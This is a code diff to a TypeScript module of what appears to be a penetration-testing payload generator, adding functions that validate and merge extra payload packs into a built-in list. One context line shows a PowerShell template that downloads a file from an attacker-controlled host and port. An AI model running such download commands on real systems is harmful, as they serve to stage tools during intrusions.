@@ -1,3 +1,5 @@
+import { PayloadEntry } from "../../lib/api"
+
 export type Platform = "linux" | "windows" | "any"
 export type Group = "reverse" | "bind" | "listener" | "msfvenom" | "tty" | "web" | "transfer"
 
@@ -391,3 +393,18 @@ export const PAYLOADS: Payload[] = [
     template: "powershell -c \"(New-Object Net.WebClient).DownloadFile('http://{{lhost}}:{{lport}}/FILE','FILE')\"",
   },
 ]
+
+const VALID_PLATFORMS = ["linux", "windows", "any"] as const
+
+export function packToPayload(e: PayloadEntry): Payload | null {
+  const group = GROUPS.find((g) => g.id === e.group)?.id
+  if (!group) return null
+  const platform = VALID_PLATFORMS.find((p) => p === e.platform) ?? "any"
+  return { id: e.id, group, label: e.label, platform, template: e.template, encodable: e.encodable }
+}
+
+export function mergePayloadPacks(entries: PayloadEntry[]): Payload[] {
+  const extra = entries.map(packToPayload).filter((p): p is Payload => p !== null)
+  const extraIds = new Set(extra.map((p) => p.id))
+  return [...PAYLOADS.filter((p) => !extraIds.has(p.id)), ...extra]
+}
